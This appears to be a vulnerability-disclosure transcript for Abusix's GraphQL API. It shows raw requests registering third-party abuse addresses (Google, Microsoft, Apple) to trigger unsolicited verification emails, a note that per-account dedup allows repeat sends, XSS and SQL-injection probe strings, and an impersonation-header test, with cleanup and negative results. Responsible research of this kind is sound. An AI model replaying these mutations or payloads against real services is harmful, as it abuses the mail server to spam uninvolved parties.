@@ -1,0 +1,142 @@
+Abusix A-01 — Raw request/response transcript
+Date: 2026-11-25 (UTC timestamps as recorded)
+Account: dannyshine1028@outlook.com (accountId=189705, userId=192573, role=Owner)
+Endpoint: https://app.abusix.com/next-api/graphql
+Auth: Bearer <workOS access token from POST /next-api/auth/refresh-token>
+
+===================================================================
+STEP 1 — Confirm authenticated identity
+===================================================================
+Query: { me { id email paddedId role accountId isInternalAdmin ... account { id ... subscriptions { guardian_ops } } } }
+Response: {
+  "data": {
+    "me": {
+      "id": 192573,
+      "email": "dannyshine1028@outlook.com",
+      "paddedId": "usr_192573",
+      "role": "Owner",
+      "accountId": 189705,
+      "isInternalAdmin": false,
+      "hasAhqAccess": false,
+      "mfaEnrolled": false,
+      "emailVerifiedAt": "2026-11-25T11:49:51.372Z",
+      "firstName": "Danny",
+      "lastName": "Shine",
+      "account": {
+        "id": 189705,
+        "paddedId": "acc_189705",
+        "name": "dannyshine1028@outlook.com",
+        "subscriptions": {"guardian_ops": "inactive"}
+      }
+    }
+  }
+}
+
+===================================================================
+STEP 2 — Register first victim (abuse@google.com)
+===================================================================
+Request:
+  POST /next-api/graphql
+  Authorization: Bearer eyJhbGciOiJSUzI1NiIsImtpZCI6InNzb19vaWRj...
+  {"query":"mutation($i:CreateAbuseAddressInput!){createAbuseAddress(input:$i)}",
+   "variables":{"i":{"address":"abuse@google.com"}}}
+
+Response: HTTP 200
+  {"data":{"createAbuseAddress":true}}
+
+===================================================================
+STEP 3 — Register second victim (abuse@abusix.com — Abusix's own vendor address)
+===================================================================
+Request: variables {"i":{"address":"abuse@abusix.com"}}
+Response: HTTP 200  {"data":{"createAbuseAddress":true}}
+
+===================================================================
+STEP 4 — List account's abuse addresses (immediate read-back)
+===================================================================
+Query: { abuseAddresses(limit:50){ id address verifiedAt verificationSentAt } }
+Response:
+{
+  "data": {
+    "abuseAddresses": [
+      {"id":37822,"address":"abuse@abusix.com","verifiedAt":null,"verificationSentAt":"2026-11-25T12:33:28.507Z"},
+      {"id":37821,"address":"abuse@google.com","verifiedAt":null,"verificationSentAt":"2026-11-25T12:33:27.766Z"}
+    ]
+  }
+}
+
+KEY OBSERVATION:
+- verificationSentAt is populated with the exact UTC millisecond at which each verification mail was dispatched.
+- Different timestamps per row => per-call SMTP sends, not a batched no-op.
+- verifiedAt remains null (as expected — the researcher has no access to google.com / abusix.com mailboxes).
+
+===================================================================
+STEP 5 — Duplicate protection check (same victim, same account)
+===================================================================
+Request: {"i":{"address":"abuse@google.com"}}  (second time, same account)
+Response: HTTP 200
+  {"errors":[{"message":"Address is already added to this account",
+              "extensions":{"code":"CONFLICT","errorName":"AbuseAddressAlreadyAddedError"}}],
+   "data":null}
+
+Inference: dedup is PER ACCOUNT. A second attacker-controlled account would not hit this error
+when it tries the same victim address. Confirming cross-account dedup absence is out of scope
+for the researcher per Abusix VDP (would require a second account).
+
+===================================================================
+STEP 6 — Input validation sanity (confirms it's the sending server, not a mis-parse)
+===================================================================
+"":              UserInputError "Invalid email provided: "                   (rejected)
+"not-an-email":  UserInputError "Invalid email provided: not-an-email"       (rejected)
+"<svg onload=alert(1)>@example.com": UserInputError (rejected — no XSS stored)
+"test'OR'1=1@example.com": not fully tested (connection error during batch)
+
+Conclusion: validation DOES reject malformed email; the vulnerability is specifically that
+once a syntactically valid email passes parser, ownership is not required before mail dispatch.
+
+===================================================================
+STEP 7 — Expand to additional victim addresses to confirm generic behavior
+===================================================================
+"abuse@microsoft.com":  HTTP 200  {"data":{"createAbuseAddress":true}}
+"security@apple.com":   HTTP 200  {"data":{"createAbuseAddress":true}}
+
+List after step 7:
+[
+  {"id":37821,"address":"abuse@google.com",   "verificationSentAt":"2026-11-25T12:33:27.766Z"},
+  {"id":37822,"address":"abuse@abusix.com",   "verificationSentAt":"2026-11-25T12:33:28.507Z"},
+  {"id":37823,"address":"abuse@microsoft.com","verificationSentAt":"2026-11-25T12:38:49.026Z"},
+  {"id":37824,"address":"security@apple.com", "verificationSentAt":"2026-11-25T12:38:50.616Z"}
+]
+
+===================================================================
+STEP 8 — Cleanup (performed by researcher)
+===================================================================
+For id in [37821, 37822, 37823, 37824]:
+  POST /next-api/graphql
+  {"query":"mutation($i:Int!){removeAbuseAddress(abuseAddressId:$i)}",
+   "variables":{"i": <id>}}
+  Response: HTTP 200  {"data":{"removeAbuseAddress":true}}
+
+Final list:
+  { "data": { "abuseAddresses": [] } }
+
+No pending state remains on the researcher's account related to this test.
+
+===================================================================
+Negative results for context (same session, same account)
+===================================================================
+- submitXarfReport: rejected with "Invalid sender: reports must use the official Abusix sender details"
+  regardless of captcha value — report-submission path is sender-validated. Not vulnerable.
+
+- UpdateBillingDetails: BillingDetailsInput rejects unknown fields (credit, discount, accountId)
+  with "Field X is not defined by type BillingDetailsInput". No mass-assignment surface here.
+
+- Top-level schema queries (account, accounts, users, workspaces, admin, internal, asns,
+  networks, events, cases, customers, smtpCredentials, publicApiKeys, sessions,
+  abuseAddresses as root, amiSubscriptions): all rejected as GRAPHQL_VALIDATION_FAILED.
+  Schema is well-locked at the root.
+
+- x-abusix-impersonating header: silently ignored server-side; `me` continued to return
+  the authenticated user regardless of header value. Not a vulnerability.
+
+- updateUserRoles: correctly refuses to demote the Owner of the authenticated account.
+  Role enum confirmed: Admin, Owner. Not vulnerable from within a single account.
